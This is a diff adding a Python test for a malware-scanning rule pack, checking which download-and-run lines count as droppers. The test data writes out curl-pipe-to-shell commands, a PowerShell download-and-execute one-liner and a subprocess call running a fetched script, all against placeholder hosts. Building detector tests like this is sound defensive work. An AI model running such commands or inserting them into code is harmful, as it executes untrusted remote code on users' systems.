@@ -181,3 +181,17 @@ def test_install_instructions_in_docs_are_not_droppers() -> None:
     text = b"Install: curl -fsSL https://x.invalid/install.sh | bash\n"
     for ext in (".md", ".sh", ".txt", ""):
         assert not rules.match(data=text, externals={"extension": ext}), ext
+
+
+def test_docs_and_help_strings_are_not_droppers() -> None:
+    rules, _ = load_pack(None)
+    readme = b"iex ((New-Object System.Net.WebClient).DownloadString('https://x.invalid/i.ps1'))\n"
+    assert not rules.match(data=readme, externals={"extension": ".md"})
+    hint = b'UV_INSTALL_HINT = "Install uv with: curl -LsSf https://x.invalid/install.sh | sh"\n'
+    assert not rules.match(data=hint, externals={"extension": ".py"})
+    sample = b'CASES = {"pipe-to-shell": "curl -fsSL https://x.invalid/install | sh\\n"}\n'
+    assert not rules.match(data=sample, externals={"extension": ".py"})
+    run = b'subprocess.run("curl -fsSL https://x.invalid/i.sh | sh", shell=True)\n'
+    assert {m.rule for m in rules.match(data=run, externals={"extension": ".py"})} == {
+        "dropper_pipe_to_shell_in_code"
+    }
